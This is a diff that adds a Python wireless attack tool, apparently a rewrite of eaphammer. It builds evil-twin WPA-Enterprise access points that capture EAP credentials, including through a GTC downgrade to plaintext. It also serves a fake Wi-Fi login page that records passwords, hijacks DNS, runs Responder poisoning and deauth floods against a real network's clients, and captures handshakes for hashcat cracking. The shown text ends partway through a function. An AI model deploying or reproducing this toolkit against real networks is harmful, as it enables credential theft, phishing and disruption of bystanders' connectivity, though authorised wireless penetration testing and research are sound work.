@@ -1,0 +1,1982 @@
+#!/usr/bin/env python3
+"""
+eaphammer-ng - a modern, maintained-stack replacement for eaphammer.
+
+Drives Pentoo's hostapd-mana (v2.12) to run WPA/2-Enterprise rogue AP
+(evil twin) attacks, capturing EAP credentials via MANA WPE mode.
+Adds: karma/known-beacons, EAP method negotiation (incl. GTC downgrade),
+captive portal for open networks, and WPA-PSK handshake capture.
+Python stdlib only - no pip, no bundled forks of anything.
+"""
+
+import argparse
+import atexit
+import os
+import re
+import signal
+import subprocess
+import sys
+import threading
+import time
+import urllib.parse
+from datetime import datetime
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+ROOT = os.path.dirname(os.path.abspath(__file__))
+CERTS_DIR = os.path.join(ROOT, "certs")
+RUN_DIR = os.path.join(ROOT, "run")
+LOOT_DIR = os.path.join(ROOT, "loot")
+LOG_DIR = os.path.join(ROOT, "logs")
+PORTAL_DIR = os.path.join(ROOT, "portal")
+
+BANNER = r"""
+                  _
+  ___  __ _ _ __ | |__   __ _ _ __ ___  _ __ ___   ___ _ __      _ __   __ _
+ / _ \/ _` | '_ \| '_ \ / _` | '_ ` _ \| '_ ` _ \ / _ \ '__|____| '_ \ / _` |
+|  __/ (_| | |_) | | | | (_| | | | | | | | | | | |  __/ | |_____| | | | (_| |
+ \___|\__,_| .__/|_| |_|\__,_|_| |_| |_|_| |_| |_|\___|_|       |_| |_|\__, |
+           |_|                                                         |___/
+        WPA-Enterprise evil twin suite - ng edition
+"""
+
+HOSTAPD_BIN = "/usr/sbin/hostapd-mana"
+OPENSSL_BIN = "/usr/bin/openssl"
+DNSMASQ_BIN = "/usr/sbin/dnsmasq"
+HCXPCAPNGTOOL_BIN = "/usr/bin/hcxpcapngtool"
+
+PORTAL_NET = "10.87.0.1"
+PORTAL_MASK = "255.255.255.0"
+
+for d in (CERTS_DIR, RUN_DIR, LOOT_DIR, LOG_DIR, PORTAL_DIR):
+    os.makedirs(d, exist_ok=True)
+
+# ---------------------------------------------------------------------------
+# exit cleanup: track everything we mutate so we can restore on exit
+# ---------------------------------------------------------------------------
+
+CREATED_MONS = set()    # monitor VIFs we created ("mon-wlan2", ...)
+AP_IFACES = set()       # physical ifaces we flipped to __ap mode
+TEMP_PATTERNS = [       # our temp files in /tmp/kilo
+    "/tmp/kilo/wpa-certscan-*",
+    "/tmp/kilo/wpa-spray-*",
+    "/tmp/kilo/wpa_ctrl_*",
+    "/tmp/kilo/scan-*",
+]
+
+
+def cleanup_all():
+    """Restore network state and remove temp files. Safe to call twice."""
+    for mon in sorted(CREATED_MONS):
+        if os.path.exists("/sys/class/net/" + mon):
+            run(["iw", "dev", mon, "del"], capture_output=True)
+            print("[*] cleanup: removed monitor iface %s" % mon)
+    CREATED_MONS.clear()
+    for iface in sorted(AP_IFACES):
+        run(["ip", "link", "set", "dev", iface, "down"], capture_output=True)
+        run(["iw", "dev", iface, "set", "type", "managed"],
+            check=False, capture_output=True)
+        run(["ip", "link", "set", "dev", iface, "up"], capture_output=True)
+        print("[*] cleanup: restored %s to managed mode" % iface)
+    AP_IFACES.clear()
+    import glob
+    removed = []
+    for pat in TEMP_PATTERNS:
+        for f in glob.glob(pat):
+            try:
+                os.remove(f)
+                removed.append(f)
+            except OSError:
+                pass
+    if removed:
+        print("[*] cleanup: removed %d temp file(s) from /tmp/kilo" % len(removed))
+
+
+atexit.register(cleanup_all)
+
+
+def die(msg):
+    print("[!] %s" % msg)
+    sys.exit(1)
+
+
+def require_root():
+    if os.getuid() != 0:
+        die("must run as root")
+
+
+def require_bin(path, name):
+    if not os.path.exists(path):
+        die("%s not found at %s" % (name, path))
+
+
+def run(cmd, check=False, **kw):
+    p = subprocess.run(cmd, **kw)
+    if check and p.returncode != 0:
+        die("command failed: %s" % " ".join(cmd))
+    return p
+
+
+# ---------------------------------------------------------------------------
+# certs subcommand
+# ---------------------------------------------------------------------------
+
+def cmd_certs(args):
+    require_bin(OPENSSL_BIN, "openssl")
+    ca_key = os.path.join(CERTS_DIR, "ca.key")
+    ca_crt = os.path.join(CERTS_DIR, "ca.pem")
+    srv_key = os.path.join(CERTS_DIR, "server.key")
+    srv_crt = os.path.join(CERTS_DIR, "server.pem")
+    dh = os.path.join(CERTS_DIR, "dhparam.pem")
+
+    if os.path.exists(ca_crt) and not args.force:
+        print("[*] certificates already exist in %s (use --force to regenerate)" % CERTS_DIR)
+        return
+
+    subj_ca = "/C=%s/ST=%s/L=%s/O=%s/OU=%s/CN=%s" % (
+        args.country, args.state, args.city, args.org, args.ou, args.ca_cn)
+    subj_srv = "/C=%s/ST=%s/L=%s/O=%s/OU=%s/CN=%s" % (
+        args.country, args.state, args.city, args.org, args.ou, args.cn)
+
+    print("[*] generating CA key/cert...")
+    run(["openssl", "req", "-x509", "-newkey", "rsa:4096", "-nodes",
+         "-keyout", ca_key, "-out", ca_crt, "-days", "3650",
+         "-subj", subj_ca], check=True)
+
+    print("[*] generating server key and CSR...")
+    run(["openssl", "req", "-newkey", "rsa:2048", "-nodes",
+         "-keyout", srv_key, "-out", os.path.join(CERTS_DIR, "server.csr"),
+         "-subj", subj_srv], check=True)
+
+    print("[*] signing server cert with CA...")
+    ext = os.path.join(CERTS_DIR, "server.ext")
+    with open(ext, "w") as fd:
+        fd.write("basicConstraints=CA:FALSE\nkeyUsage=digitalSignature,keyEncipherment\n"
+                 "extendedKeyUsage=serverAuth,clientAuth\nsubjectAltName=DNS:%s\n" % args.cn)
+    run(["openssl", "x509", "-req", "-in", os.path.join(CERTS_DIR, "server.csr"),
+         "-CA", ca_crt, "-CAkey", ca_key, "-CAcreateserial",
+         "-out", srv_crt, "-days", "3650", "-extfile", ext], check=True)
+    os.remove(ext)
+
+    if args.dh and not os.path.exists(dh):
+        print("[*] generating DH params (2048) - this can take a few minutes...")
+        run(["openssl", "dhparam", "-out", dh, "2048"], check=True)
+
+    os.chmod(ca_key, 0o600)
+    os.chmod(srv_key, 0o600)
+    print("[+] certificates written to %s" % CERTS_DIR)
+
+
+# ---------------------------------------------------------------------------
+# hostapd-mana config generation
+# ---------------------------------------------------------------------------
+
+# EAP method negotiation presets. Only methods this hostapd-mana build's
+# eap_user parser accepts are used: PEAP, TTLS (+TTLS-PAP/CHAP/MSCHAP/MSCHAPV2),
+# MSCHAPV2, MD5, GTC.
+NEGOTIATE_PRESETS = {
+    "balanced":      ("PEAP,TTLS", "GTC,MSCHAPV2,MD5"),
+    "speed":         ("PEAP,TTLS", "MSCHAPV2,MD5"),
+    "weakest":       ("PEAP,TTLS", "GTC,TTLS-PAP,MD5"),
+    "gtc_downgrade": ("PEAP [ver=1]", "GTC"),
+}
+
+
+def gen_eap_user(path, negotiate="balanced"):
+    phase1, phase2 = NEGOTIATE_PRESETS[negotiate]
+    # MANA rewrites the tunneled phase-2 identity to "t" and authenticates as
+    # user t / password t to make the client reveal its credential material.
+    # The [2] flag marks the entry as a tunneled phase-2 user.
+    with open(path, "w") as fd:
+        fd.write("*\t%s\n" % phase1)
+        fd.write("\"t\"\t%s\t\"t\" [2]\n" % phase2)
+
+
+def gen_hostapd_conf(args, iface, conf_path, eap_user_path, credout_path,
+                     ssid_filter_path=None):
+    lines = [
+        "interface=%s" % iface,
+        "driver=nl80211",
+        "ssid=%s" % args.essid,
+        "channel=%s" % (args.channel or "6"),
+        "hw_mode=%s" % args.hw_mode,
+        "logger_syslog=-1",
+        "logger_stdout=-1",
+        "logger_syslog_level=2",
+        "logger_stdout_level=2",
+    ]
+    if args.auth == "wpa-eap":
+        lines += [
+            "ieee8021x=1",
+            "auth_algs=1",
+            "wpa=2",
+            "wpa_key_mgmt=WPA-EAP",
+            "wpa_pairwise=CCMP TKIP",
+            "rsn_pairwise=CCMP",
+            "eap_server=1",
+            "eap_user_file=%s" % eap_user_path,
+            "ca_cert=%s" % os.path.join(CERTS_DIR, "ca.pem"),
+            "server_cert=%s" % os.path.join(CERTS_DIR, "server.pem"),
+            "private_key=%s" % os.path.join(CERTS_DIR, "server.key"),
+        ]
+        dh = os.path.join(CERTS_DIR, "dhparam.pem")
+        if os.path.exists(dh):
+            lines.append("dh_file=%s" % dh)
+        lines += [
+            "mana_wpe=1",
+            "mana_credout=%s" % credout_path,
+            "mana_eapsuccess=1",
+            "mana_eaptls=1",
+            "mana_macacl=0",
+        ]
+        if args.loud:
+            lines.append("mana_loud=1")
+        if args.karma:
+            lines.append("mana_loud=%d" % (1 if args.loud else 0))
+    elif args.auth == "open":
+        lines += ["auth_algs=1"]
+    elif args.auth == "wpa-psk":
+        if not args.wpa_passphrase:
+            die("--wpa-passphrase required for wpa-psk")
+        lines += [
+            "wpa=2",
+            "wpa_passphrase=%s" % args.wpa_passphrase,
+            "wpa_key_mgmt=WPA-PSK",
+            "rsn_pairwise=CCMP",
+        ]
+    if args.known_ssids:
+        # known-beacons: only respond with SSIDs on this list (allowlist mode)
+        with open(ssid_filter_path, "w") as fd:
+            for s in args.known_ssids:
+                fd.write(s + "\n")
+        lines += [
+            "mana_ssid_filter_file=%s" % ssid_filter_path,
+            "mana_ssid_filter_type=1",
+            "mana_loud=1",
+        ]
+    if args.cloaking == "full":
+        lines.append("ignore_broadcast_ssid=1")
+    elif args.cloaking == "zeroes":
+        lines.append("ignore_broadcast_ssid=2")
+    if args.pmf != "disable":
+        lines += ["ieee80211w=%d" % (1 if args.pmf == "enable" else 2)]
+    with open(conf_path, "w") as fd:
+        fd.write("\n".join(lines) + "\n")
+    return conf_path
+
+
+# ---------------------------------------------------------------------------
+# credential parsing
+# ---------------------------------------------------------------------------
+
+CRED_BLOCK = re.compile(
+    r"username:\s*(?P<user>\S+).*?"
+    r"challenge:\s*(?P<chal>[0-9a-fA-F:]+).*?"
+    r"response:\s*(?P<resp>[0-9a-fA-F:]+)",
+    re.DOTALL)
+
+
+def parse_credout(text):
+    """Return list of credential dicts from MANA WPE credout/stdout text."""
+    creds = []
+    # classic WPE format: username:/challenge:/response: blocks
+    for m in CRED_BLOCK.finditer(text):
+        creds.append({
+            "type": "mschapv2",
+            "user": m.group("user"),
+            "challenge": m.group("chal").replace(":", "").lower(),
+            "response": m.group("resp").replace(":", "").lower(),
+        })
+    # MANA credout format:
+    # [EAP-MSCHAPV2 ASLEAP user=bobo]  asleap -C <chal> -R <resp>
+    for m in re.finditer(r"asleap\s+-C\s+([0-9a-fA-F:]+)\s+-R\s+([0-9a-fA-F:]+)", text):
+        user = None
+        um = re.search(r"user=([^\]\s]+)", text[:m.start()][-120:])
+        if um:
+            user = um.group(1)
+        creds.append({
+            "type": "mschapv2",
+            "user": user or "unknown",
+            "challenge": m.group(1).replace(":", "").lower(),
+            "response": m.group(2).replace(":", "").lower(),
+        })
+    # JTR line: user:$NETNTLM$<chal>$<resp>
+    for m in re.finditer(r"(\S+):\$NETNTLM\$([0-9a-f]+)\$([0-9a-f]+)", text):
+        creds.append({
+            "type": "mschapv2",
+            "user": m.group(1),
+            "challenge": m.group(2).lower(),
+            "response": m.group(3).lower(),
+        })
+    # plaintext (PAP / GTC downgraded) lines:  username: x password: y
+    for m in re.finditer(r"username:\s*(\S+)\s+password:\s*(\S+)", text):
+        creds.append({"type": "plaintext", "user": m.group(1), "password": m.group(2)})
+    # MANA GTC/PAP plaintext lines, e.g.:
+    #   MANA EAP EAP-GTC user=alice password=Secret1!
+    #   [EAP-TTLS-PAP ...] user=bob password=pw
+    for line in text.splitlines():
+        if ("GTC" in line or "PAP" in line) and "user=" in line and "password=" in line:
+            m = re.search(r"user=([^\]\s]+)\s+password=(\S+)", line)
+            if m:
+                creds.append({"type": "plaintext", "user": m.group(1),
+                              "password": m.group(2)})
+    # dedupe by user+challenge+response+password
+    seen = set()
+    uniq = []
+    for c in creds:
+        k = (c["user"], c.get("challenge"), c.get("response"), c.get("password"))
+        if k not in seen:
+            seen.add(k)
+            uniq.append(c)
+    return uniq
+
+
+def format_cred(c):
+    if c["type"] == "plaintext":
+        return "plaintext user=%s password=%s" % (c["user"], c["password"])
+    return "mschapv2 user=%s challenge=%s response=%s" % (
+        c["user"], c["challenge"], c["response"])
+
+
+def hashcat_line(c):
+    # mode 5500 (NetNTLMv1 / MSCHAPv2)
+    if c["type"] != "mschapv2":
+        return None
+    resp = c["response"]
+    if len(resp) < 48:
+        return None
+    return "%s::::%s:%s" % (c["user"], c["response"][:48], c["challenge"])
+
+
+# ---------------------------------------------------------------------------
+# captive portal
+# ---------------------------------------------------------------------------
+
+PORTAL_PAGE = """<!DOCTYPE html>
+<html><head><title>WiFi Login</title>
+<style>
+body{{font-family:sans-serif;background:#f0f2f5;display:flex;justify-content:center;
+      align-items:center;height:100vh;margin:0}}
+.card{{background:#fff;padding:32px;border-radius:8px;box-shadow:0 2px 8px rgba(0,0,0,.15);
+       width:320px;text-align:center}}
+input{{width:90%;padding:10px;margin:6px 0;border:1px solid #ccc;border-radius:4px}}
+button{{width:95%;padding:10px;margin-top:12px;background:#1877f2;color:#fff;border:0;
+        border-radius:4px;font-size:15px}}
+.ok{{color:#2e7d32}}.err{{color:#c62828}}
+</style></head><body>
+<div class="card">
+  <h2>{essid}</h2>
+  <p>Sign in to access the network</p>
+  {msg}
+  <form method="POST" action="/login">
+    <input name="username" placeholder="Username" required><br>
+    <input name="password" type="password" placeholder="Password" required><br>
+    <button type="submit">Connect</button>
+  </form>
+</div></body></html>"""
+
+
+class PortalHandler(BaseHTTPRequestHandler):
+    loot_path = "/dev/null"
+    essid = "WiFi"
+
+    def log_message(self, fmt, *a):
+        pass
+
+    def _serve(self, msg=""):
+        page = PORTAL_PAGE.format(essid=PortalHandler.essid, msg=msg)
+        body = page.encode()
+        self.send_response(200)
+        self.send_header("Content-Type", "text/html")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_GET(self):
+        # captive portal probes: answer anything with the portal
+        self._serve()
+
+    def do_POST(self):
+        n = int(self.headers.get("Content-Length", 0))
+        form = urllib.parse.parse_qs(self.rfile.read(n).decode())
+        user = form.get("username", [""])[0]
+        pw = form.get("password", [""])[0]
+        ua = self.headers.get("User-Agent", "-")
+        stamp = datetime.now().strftime("%H:%M:%S")
+        line = "[%s] portal user=%s password=%s (ua=%s ip=%s)" % (
+            stamp, user, pw, ua, self.client_address[0])
+        print("[+] " + line)
+        with open(PortalHandler.loot_path, "a") as fd:
+            fd.write(line + "\n")
+        self._serve('<p class="ok">Connected! You may close this page.</p>')
+
+
+class PortalServer:
+    def __init__(self, essid, loot_path, port=80):
+        PortalHandler.essid = essid
+        PortalHandler.loot_path = loot_path
+        self.httpd = ThreadingHTTPServer(("0.0.0.0", port), PortalHandler)
+        self.thread = threading.Thread(target=self.httpd.serve_forever, daemon=True)
+
+    def start(self):
+        self.thread.start()
+
+    def stop(self):
+        self.httpd.shutdown()
+        self.httpd.server_close()
+
+
+def start_dnsmasq(iface, conf_path, log_path):
+    conf = "\n".join([
+        "interface=%s" % iface,
+        "bind-interfaces",
+        "dhcp-range=10.87.0.50,10.87.0.150,12h",
+        "dhcp-option=3,%s" % PORTAL_NET,
+        "dhcp-option=6,%s" % PORTAL_NET,
+        "address=/#/%s" % PORTAL_NET,
+        "no-resolv",
+        "log-queries",
+    ])
+    with open(conf_path, "w") as fd:
+        fd.write(conf + "\n")
+    logfd = open(log_path, "ab")
+    return subprocess.Popen([DNSMASQ_BIN, "-C", conf_path, "-d"],
+                            stdout=logfd, stderr=subprocess.STDOUT)
+
+
+# ---------------------------------------------------------------------------
+# attack runner
+# ---------------------------------------------------------------------------
+
+def tail_credout(path, stop):
+    seen = ""
+    while not stop["flag"]:
+        try:
+            with open(path) as fd:
+                data = fd.read()
+        except OSError:
+            data = ""
+        if data != seen:
+            new = data[len(seen):] if data.startswith(seen) else data
+            seen = data
+            for c in parse_credout(new):
+                yield c
+        time.sleep(1)
+
+
+def cmd_run(args):
+    require_root()
+    require_bin(HOSTAPD_BIN, "hostapd-mana")
+    if args.auth == "wpa-eap":
+        for f in ("ca.pem", "server.pem", "server.key"):
+            if not os.path.exists(os.path.join(CERTS_DIR, f)):
+                die("missing %s - run: %s certs" % (f, sys.argv[0]))
+    if args.negotiate == "gtc_downgrade" and args.auth != "wpa-eap":
+        die("--negotiate gtc_downgrade requires --auth wpa-eap")
+    if args.portal and args.auth != "open":
+        die("--portal requires --auth open")
+
+    ts = datetime.now().strftime("%Y%m%d-%H%M%S")
+    conf = os.path.join(RUN_DIR, "hostapd-%s.conf" % ts)
+    eap_user = os.path.join(RUN_DIR, "eap_user-%s" % ts)
+    credout = os.path.join(RUN_DIR, "credout-%s" % ts)
+    ssid_filter = os.path.join(RUN_DIR, "ssid-filter-%s" % ts)
+    logfile = os.path.join(LOG_DIR, "hostapd-%s.log" % ts)
+    loot = os.path.join(LOOT_DIR, "creds-%s.txt" % ts)
+
+    gen_eap_user(eap_user, args.negotiate)
+    gen_hostapd_conf(args, args.iface, conf, eap_user, credout, ssid_filter)
+    open(credout, "w").close()
+    print("[*] config: %s" % conf)
+    print("[*] creds file: %s" % credout)
+    print("[*] negotiate: %s" % args.negotiate)
+
+    # interface prep
+    run(["ip", "link", "set", "dev", args.iface, "down"])
+    run(["iw", "dev", args.iface, "set", "type", "__ap"], check=False)
+    AP_IFACES.add(args.iface)
+    run(["ip", "link", "set", "dev", args.iface, "up"])
+
+    children = []       # (name, Popen)
+    portal = None
+    pcap_path = None
+
+    def cleanup():
+        for name, p in reversed(children):
+            try:
+                p.terminate()
+                p.wait(timeout=3)
+            except Exception:
+                try:
+                    p.kill()
+                except Exception:
+                    pass
+            print("[*] stopped %s" % name)
+        if portal:
+            portal.stop()
+            print("[*] stopped portal http server")
+        if pcap_path:
+            convert_pcap(pcap_path, ts)
+        run(["ip", "link", "set", "dev", args.iface, "down"])
+
+    def shutdown(sig, frame):
+        print("\n[*] shutting down...")
+        stop["flag"] = True
+        try:
+            proc.terminate()
+            proc.wait(timeout=5)
+        except Exception:
+            proc.kill()
+        cleanup()
+        print("[+] stopped. logs: %s" % logfile)
+        sys.exit(0)
+
+    logfd = open(logfile, "ab")
+    proc = subprocess.Popen([HOSTAPD_BIN, "-dd", conf],
+                            stdout=logfd, stderr=subprocess.STDOUT)
+    stop = {"flag": False}
+    signal.signal(signal.SIGINT, shutdown)
+    signal.signal(signal.SIGTERM, shutdown)
+
+    print("[*] AP starting on %s (essid=%s auth=%s karma=%s loud=%s known_ssids=%d)" % (
+        args.iface, args.essid, args.auth, args.karma, args.loud,
+        len(args.known_ssids or [])))
+    print("[*] waiting for victims... Ctrl-C to stop\n")
+
+    # captive portal stack
+    if args.portal:
+        run(["ip", "addr", "add", "%s/%d" % (PORTAL_NET, 24), "dev", args.iface],
+            check=False)
+        dnsmasq_log = os.path.join(LOG_DIR, "dnsmasq-%s.log" % ts)
+        children.append(("dnsmasq", start_dnsmasq(
+            args.iface, os.path.join(RUN_DIR, "dnsmasq-%s.conf" % ts), dnsmasq_log)))
+        portal = PortalServer(args.essid, loot)
+        portal.start()
+        print("[*] captive portal on http://%s (dhcp 10.87.0.50-150)" % PORTAL_NET)
+        if args.responder:
+            require_bin("/usr/sbin/responder", "responder")
+            resp_log = os.path.join(LOG_DIR, "responder-%s.log" % ts)
+            respfd = open(resp_log, "ab")
+            children.append(("responder", subprocess.Popen(
+                ["/usr/sbin/responder", "-I", args.iface],
+                stdout=respfd, stderr=subprocess.STDOUT)))
+            print("[*] Responder poisoning on %s (log: %s)" % (args.iface, resp_log))
+
+    # concurrent deauth of the real AP's clients - may use a second radio,
+    # or the SAME radio as the AP via a monitor VIF (works when the real AP
+    # is on our channel)
+    if args.deauth_iface:
+        require_bin("/usr/sbin/aireplay-ng", "aireplay-ng")
+        if not args.deauth_bssid:
+            die("--deauth-bssid required with --deauth-iface")
+        mon = set_monitor(args.deauth_iface)
+        if args.deauth_iface != args.iface:
+            run(["iw", "dev", mon, "set", "channel",
+                 str(args.channel or 6)], capture_output=True)
+        children.append(("aireplay-ng", subprocess.Popen(
+            ["/usr/sbin/aireplay-ng", "--ignore-negative-one",
+             "--deauth", str(args.deauth_count),
+             "-a", args.deauth_bssid, mon],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)))
+        print("[*] deauthing clients of %s via %s" % (
+            args.deauth_bssid, mon))
+
+    # handshake capture - sniffed via a monitor VIF on the AP radio itself,
+    # so a single radio handles AP + capture (thanks to VIF support)
+    if args.capture:
+        require_bin("/usr/sbin/tcpdump", "tcpdump")
+        mon = set_monitor(args.iface)
+        # mon VIF inherits the AP's channel; explicit set may EBUSY - ignore
+        run(["iw", "dev", mon, "set", "channel", str(args.channel or 6)],
+            capture_output=True)
+        pcap_path = os.path.join(LOOT_DIR, "handshake-%s.cap" % ts)
+        children.append(("tcpdump", subprocess.Popen(
+            ["/usr/sbin/tcpdump", "-i", mon, "-w", pcap_path,
+             "ether", "proto", "0x888e"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)))
+        print("[*] capturing EAPOL handshakes on %s -> %s" % (mon, pcap_path))
+
+    got = set()
+    for c in tail_credout(credout, stop):
+        line = format_cred(c)
+        if line in got:
+            continue
+        got.add(line)
+        stamp = datetime.now().strftime("%H:%M:%S")
+        print("[%s] %s" % (stamp, line))
+        with open(loot, "a") as fd:
+            fd.write(line + "\n")
+            hc = hashcat_line(c)
+            if hc:
+                fd.write("  hashcat(5500): %s\n" % hc)
+        print("[+] saved to %s" % loot)
+
+
+def convert_pcap(pcap_path, ts):
+    require_bin(HCXPCAPNGTOOL_BIN, "hcxpcapngtool")
+    out = os.path.join(LOOT_DIR, "hc22000-%s.22000" % ts)
+    run([HCXPCAPNGTOOL_BIN, "-o", out, pcap_path],
+        capture_output=True, text=True)
+    if os.path.exists(out) and os.path.getsize(out) > 0:
+        print("[+] handshake hash written to %s" % out)
+        print("[*] crack with: hashcat -m 22000 %s <wordlist>" % out)
+    else:
+        print("[-] no complete handshake in %s (capture longer next time)" % pcap_path)
+
+
+# ---------------------------------------------------------------------------
+# cert-scan subcommand: capture and analyze the real AP's RADIUS server cert
+# ---------------------------------------------------------------------------
+
+CERT_PROBE_CONF = """ctrl_interface=/tmp/kilo/wpa_ctrl_certscan_{rand}
+mac_addr=0
+preassoc_mac_addr=0
+network={{
+    ssid="{essid}"
+    {bssid_line}
+    key_mgmt=WPA-EAP
+    eap=PEAP
+    phase1="peapver=0"
+    phase2="auth=MSCHAPV2"
+    identity="certprobe"
+    password="certprobe"
+    ca_cert="{ca}"
+    scan_ssid=1
+}}
+"""
+
+# wpa_supplicant logs the chain on verification failure:
+#   OpenSSL: certificate subject: 'CN=..., O=...'
+#   OpenSSL: certificate issuer: 'CN=..., O=...'
+CERT_FIELD = re.compile(
+    r"OpenSSL: certificate (subject|issuer): '(?P<dn>[^']+)'"
+    r"(?:.*?depth (?P<depth>\d+))?")
+
+
+def ensure_probe_ca():
+    ca = os.path.join(CERTS_DIR, "probe-ca.pem")
+    key = os.path.join(CERTS_DIR, "probe-ca.key")
+    if not os.path.exists(ca):
+        run([OPENSSL_BIN, "req", "-x509", "-newkey", "rsa:2048", "-nodes",
+             "-keyout", key, "-out", ca, "-days", "1",
+             "-subj", "/CN=Neweaphammer Probe CA"], check=True)
+    return ca
+
+
+# --- EAPOL / EAP-PEAP TLS certificate extraction ---------------------------
+# The PEAP outer TLS handshake (server cert included) is plaintext on the air.
+# We sniff EAPOL while probing, reassemble fragmented EAP-TLS messages, and
+# pull the x509 DER certs out of the TLS Certificate handshake message.
+
+def parse_eapol_certs(pcap_path, client_certs=False):
+    """Extract DER certificates from a pcap of EAPOL frames.
+
+    If client_certs=True, extracts client certificates from EAP-Response (EAP-TLS).
+    Otherwise extracts server certificates from EAP-Request (EAP-TLS/PEAP).
+    """
+    data = open(pcap_path, "rb").read()
+    certs = []
+    if len(data) < 24:
+        return certs
+    magic = data[:4]
+    if magic == b"\xd4\xc3\xb2\xa1":
+        endian = "little"
+    elif magic == b"\xa1\xb2\xc3\xd4":
+        endian = "big"
+    else:
+        return certs  # pcapng or unknown - try raw scan fallback
+    linktype = int.from_bytes(data[20:24], "little")
+    off = 24
+    fragments = {}   # tls data reassembly per EAP id
+    while off + 16 <= len(data):
+        caplen = int.from_bytes(data[off + 8:off + 12], endian)
+        pkt = data[off + 16:off + 16 + caplen]
+        off += 16 + caplen
+        # find EAPOL payload
+        if linktype == 1:          # ethernet
+            if len(pkt) < 14 or pkt[12:14] != b"\x88\x8e":
+                continue
+            eapol = pkt[14:]
+        elif linktype == 113:      # linux SLL
+            if len(pkt) < 16 or pkt[14:16] != b"\x88\x8e":
+                continue
+            eapol = pkt[16:]
+        else:
+            # unknown linktype: brute-force scan for EAPOL start
+            idx = pkt.find(b"\x01\x03\x00")
+            eapol = pkt[idx:] if idx >= 0 else b""
+        if len(eapol) < 10:
+            continue
+        eapol_len = int.from_bytes(eapol[2:4], "big")
+        body = eapol[4:4 + eapol_len]
+        if len(body) < 6:
+            continue
+        eap_code, eap_id = body[0], body[1]
+        # Server certs: EAP-Request (code=1) with EAP-TLS (13) or PEAP (25)
+        # Client certs: EAP-Response (code=2) with EAP-TLS (13)
+        if not client_certs:
+            if eap_code != 1:
+                continue
+            eap_type = body[4]
+            if eap_type not in (13, 25):
+                continue
+        else:
+            if eap_code != 2:
+                continue
+            eap_type = body[4]
+            if eap_type != 13:
+                continue
+        tls = body[5:]
+        if not tls:
+            continue
+        flags = tls[0]
+        payload = tls[1:]
+        if flags & 0x80 and not (flags & 0x40 and fragments):
+            # L bit: 4-byte total length, start of a fragmented message
+            # (L|M together mid-stream is treated as a continuation)
+            total = int.from_bytes(payload[:4], "big")
+            payload = payload[4:]
+            fragments[eap_id] = {"total": total, "data": bytearray(payload),
+                                 "type": eap_type}
+        elif flags & 0x40:          # M bit: continuation (tolerate id changes)
+            key = eap_id if eap_id in fragments else (
+                list(fragments)[-1] if fragments else None)
+            if key is None:
+                continue
+            fragments[key]["data"] += payload
+        else:
+            # no L/M flags: single message - unless a fragmented reassembly
+            # is still open, in which case this is its final fragment
+            open_key = next((k for k in fragments
+                             if len(fragments[k]["data"]) < fragments[k]["total"]), None)
+            if open_key is not None:
+                fragments[open_key]["data"] += payload
+            else:
+                fragments[eap_id] = {"total": len(payload),
+                                     "data": bytearray(payload),
+                                     "type": eap_type}
+        for fid in list(fragments):
+            f = fragments[fid]
+            if len(f["data"]) >= f["total"]:
+                certs += extract_certs_from_tls(bytes(f["data"][:f["total"]]))
+                del fragments[fid]
+    # fallback: also scan raw packet bytes for DER-looking blobs if nothing found
+    if not certs:
+        certs = brute_force_certs(data)
+    return certs
+
+
+def extract_certs_from_tls(tls_data):
+    """Parse TLS records for a Certificate handshake message; return DERs.
+
+    Handshake messages may span multiple TLS records, so record payloads are
+    concatenated into a continuous handshake stream before parsing.
+    """
+    certs = []
+    stream = bytearray()
+    i = 0
+    while i + 5 <= len(tls_data):
+        ctype = tls_data[i]
+        rec_len = int.from_bytes(tls_data[i + 3:i + 5], "big")
+        rec = tls_data[i + 5:i + 5 + rec_len]
+        if ctype == 22:
+            stream += rec
+        i += 5 + rec_len
+    pos = 0
+    while pos + 4 <= len(stream):
+        htype = stream[pos]
+        hlen = int.from_bytes(stream[pos + 1:pos + 4], "big")
+        msg = stream[pos + 4:pos + 4 + hlen]
+        pos += 4 + hlen
+        if htype != 11:            # certificate
+            continue
+        j = 3                      # skip 3-byte total chain length
+        end = min(len(msg), 3 + hlen)
+        while j + 3 <= end:
+            clen = int.from_bytes(msg[j:j + 3], "big")
+            j += 3
+            if clen <= 0 or j + clen > len(msg):
+                break
+            der = msg[j:j + clen]
+            if der[:1] == b"\x30":     # ASN.1 SEQUENCE
+                certs.append(der)
+            j += clen
+    return certs
+
+
+def brute_force_certs(blob):
+    """Last-resort scan for ASN.1 DER certificate sequences."""
+    certs = []
+    for m in re.finditer(b"\x30\x82..\x30\x82", blob, re.DOTALL):
+        start = m.start()
+        seq_len = int.from_bytes(blob[start + 2:start + 4], "big") + 4
+        der = blob[start:start + seq_len]
+        p = subprocess.run(["/usr/bin/openssl", "x509", "-inform", "DER",
+                            "-noout", "-subject"],
+                           input=der, capture_output=True)
+        if p.returncode == 0:
+            certs.append(der)
+    return certs
+
+
+def describe_certs(der_certs):
+    """Return list of (subject, issuer) from DER blobs via openssl."""
+    out = []
+    for der in der_certs:
+        p = subprocess.run(["/usr/bin/openssl", "x509", "-inform", "DER",
+                            "-noout", "-subject", "-issuer"],
+                           input=bytes(der), capture_output=True)
+        if p.returncode != 0:
+            continue
+        subj = issuer = ""
+        for line in p.stdout.decode(errors="replace").splitlines():
+            if line.startswith("subject="):
+                subj = line[8:]
+            elif line.startswith("issuer="):
+                issuer = line[7:]
+        out.append((subj, issuer, der))
+    return out
+
+
+PEER_CERT_RE = re.compile(
+    r"CTRL-EVENT-EAP-PEER-CERT depth=(\d+) subject='([^']*)'")
+
+
+def get_txpower(iface):
+    p = run(["iw", "dev", iface, "info"], capture_output=True, text=True)
+    m = re.search(r"txpower (\d+\.\d+) dBm", p.stdout)
+    return m.group(1) if m else None
+
+
+def cmd_cert_scan(args):
+    require_root()
+    require_bin("/usr/sbin/wpa_supplicant", "wpa_supplicant")
+    ca = ensure_probe_ca()
+    ts = datetime.now().strftime("%Y%m%d-%H%M%S")
+    rand = os.urandom(4).hex()
+    conf = "/tmp/kilo/wpa-certscan-%s.conf" % rand
+    bssid_line = "bssid=%s" % args.bssid if args.bssid else ""
+    with open(conf, "w") as fd:
+        fd.write(CERT_PROBE_CONF.format(
+            rand=rand, essid=args.essid, bssid_line=bssid_line, ca=ca))
+    log = "/tmp/kilo/wpa-certscan-%s.log" % rand
+
+    run(["ip", "link", "set", "dev", args.iface, "up"])
